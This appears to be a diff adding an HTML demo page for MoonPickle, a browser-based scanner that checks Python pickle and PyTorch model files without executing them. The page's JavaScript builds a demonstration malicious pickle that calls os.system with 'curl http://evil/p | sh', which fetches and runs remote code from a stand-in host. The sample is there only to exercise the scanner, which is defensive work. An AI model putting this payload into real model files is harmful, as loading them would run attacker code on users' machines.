@@ -1,0 +1,135 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>MoonPickle — Zero-Execution ML Pickle &amp; PyTorch Scanner (Wasm/JS)</title>
+  <style>
+    :root { --bg: #0f172a; --card: #1e293b; --border: #334155; --text: #f1f5f9; --muted: #94a3b8; --safe: #22c55e; --warn: #f59e0b; --danger: #ef4444; --accent: #38bdf8; }
+    * { box-sizing: border-box; }
+    body { margin: 0; font-family: system-ui, -apple-system, sans-serif; background: var(--bg); color: var(--text); line-height: 1.5; padding: 24px; }
+    main { max-width: 960px; margin: 0 auto; }
+    h1 { margin: 0 0 8px; font-size: 1.8rem; }
+    .sub { color: var(--muted); margin: 0 0 24px; }
+    .card { background: var(--card); border: 1px solid var(--border); border-radius: 12px; padding: 20px; margin-bottom: 18px; }
+    .drop { border: 2px dashed var(--accent); border-radius: 10px; padding: 28px; text-align: center; cursor: pointer; background: rgba(56, 189, 248, 0.06); }
+    .row { display: flex; gap: 12px; flex-wrap: wrap; align-items: center; margin-top: 14px; }
+    select, button { background: #0f172a; color: var(--text); border: 1px solid var(--border); border-radius: 8px; padding: 8px 14px; font-size: 0.95rem; cursor: pointer; }
+    button.primary { background: var(--accent); color: #0f172a; font-weight: 600; border: none; }
+    pre { background: #020617; border: 1px solid var(--border); border-radius: 8px; padding: 14px; overflow: auto; max-height: 360px; font-size: 0.85rem; }
+    .badge { display: inline-block; padding: 4px 12px; border-radius: 999px; font-weight: 700; font-size: 0.9rem; }
+    .SAFE { background: rgba(34,197,94,0.2); color: var(--safe); }
+    .SUSPICIOUS { background: rgba(245,158,11,0.2); color: var(--warn); }
+    .MALICIOUS { background: rgba(239,68,68,0.2); color: var(--danger); }
+  </style>
+</head>
+<body>
+  <main>
+    <h1>MoonPickle Browser Scanner</h1>
+    <p class="sub">100% client-side, zero-execution Python Pickle (Protocol 0-5) &amp; PyTorch <code>.pt</code> supply-chain scanner compiled from pure MoonBit.</p>
+
+    <div class="card">
+      <div class="drop" id="dropzone">
+        <strong>Drop a <code>.pkl</code> / <code>.pt</code> / <code>.pth</code> file here</strong> or click to browse (nothing leaves your browser).
+        <input type="file" id="fileInput" style="display:none" />
+      </div>
+      <div class="row">
+        <label>Policy:
+          <select id="policy">
+            <option value="pytorch">PyTorchSafe</option>
+            <option value="strict">StrictData</option>
+            <option value="numpy">NumPySafe</option>
+          </select>
+        </label>
+        <button class="primary" id="btnBenign">Try Safe Sample</button>
+        <button id="btnStealth">Try Stealth POPped RCE Sample</button>
+      </div>
+    </div>
+
+    <div class="card" id="resultCard" style="display:none">
+      <div class="row" style="justify-content:space-between;margin-top:0">
+        <div>Verdict: <span id="verdictBadge" class="badge"></span> <strong id="scoreLabel"></strong></div>
+        <span id="metaLabel" style="color:var(--muted)"></span>
+      </div>
+      <h3>Audit Report (JSON)</h3>
+      <pre id="reportPre"></pre>
+      <h3>Bytecode Disassembly (<code>pickletools.dis</code>)</h3>
+      <pre id="disasmPre"></pre>
+    </div>
+  </main>
+
+  <script type="module">
+    // Serve repo root with e.g. `python -m http.server 8080` and open /demo/index.html
+    // after running `moon build --target js wasm_api`.
+    import { moonpickle_scan_hex, moonpickle_disassemble_hex } from '../_build/js/debug/build/wasm_api/wasm_api.js';
+
+    const toHex = (u8) => Array.from(u8, b => b.toString(16).padStart(2, '0')).join('');
+    const policyEl = document.getElementById('policy');
+    const resultCard = document.getElementById('resultCard');
+    const verdictBadge = document.getElementById('verdictBadge');
+    const scoreLabel = document.getElementById('scoreLabel');
+    const metaLabel = document.getElementById('metaLabel');
+    const reportPre = document.getElementById('reportPre');
+    const disasmPre = document.getElementById('disasmPre');
+
+    let lastHex = '';
+
+    function analyzeHex(hex) {
+      lastHex = hex;
+      const rawJson = moonpickle_scan_hex(hex, policyEl.value);
+      const report = JSON.parse(rawJson);
+      resultCard.style.display = 'block';
+      if (report.error) {
+        verdictBadge.className = 'badge MALICIOUS';
+        verdictBadge.textContent = 'ERROR';
+        scoreLabel.textContent = '';
+        metaLabel.textContent = '';
+        reportPre.textContent = JSON.stringify(report, null, 2);
+        disasmPre.textContent = report.error;
+        return;
+      }
+      verdictBadge.className = 'badge ' + report.verdict;
+      verdictBadge.textContent = report.verdict;
+      scoreLabel.textContent = `Risk ${report.risk_score}/100`;
+      metaLabel.textContent = `Protocol v${report.protocol} · ${report.instruction_count} ops · ${report.findings.length} findings`;
+      reportPre.textContent = JSON.stringify(report, null, 2);
+      disasmPre.textContent = report.is_archive
+        ? '(ZIP/PyTorch archive — inspect individual data.pkl findings above)'
+        : moonpickle_disassemble_hex(hex);
+    }
+
+    const drop = document.getElementById('dropzone');
+    const fileInput = document.getElementById('fileInput');
+    drop.onclick = () => fileInput.click();
+    drop.ondragover = (e) => { e.preventDefault(); };
+    drop.ondrop = async (e) => {
+      e.preventDefault();
+      if (e.dataTransfer.files[0]) {
+        const buf = new Uint8Array(await e.dataTransfer.files[0].arrayBuffer());
+        analyzeHex(toHex(buf));
+      }
+    };
+    fileInput.onchange = async () => {
+      if (fileInput.files[0]) {
+        const buf = new Uint8Array(await fileInput.files[0].arrayBuffer());
+        analyzeHex(toHex(buf));
+      }
+    };
+    policyEl.onchange = () => { if (lastHex) analyzeHex(lastHex); };
+
+    document.getElementById('btnBenign').onclick = () => {
+      // {'k': 42, 'ok': True} (Protocol 4)
+      analyzeHex('80049511000000000000007d94288c016b944b2a8c026f6b9488752e');
+    };
+    document.getElementById('btnStealth').onclick = () => {
+      // GLOBAL os.system('curl http://evil/p | sh') -> REDUCE -> POP -> EMPTY_DICT -> STOP
+      const bytes = new TextEncoder().encode("cos\nsystem\n");
+      const tail = new Uint8Array([0x8c, 0x17, ...new TextEncoder().encode("curl http://evil/p | sh"), 0x85, 0x52, 0x30, 0x7d, 0x2e]);
+      const full = new Uint8Array(bytes.length + tail.length);
+      full.set(bytes, 0);
+      full.set(tail, bytes.length);
+      analyzeHex(toHex(full));
+    };
+  </script>
+</body>
+</html>
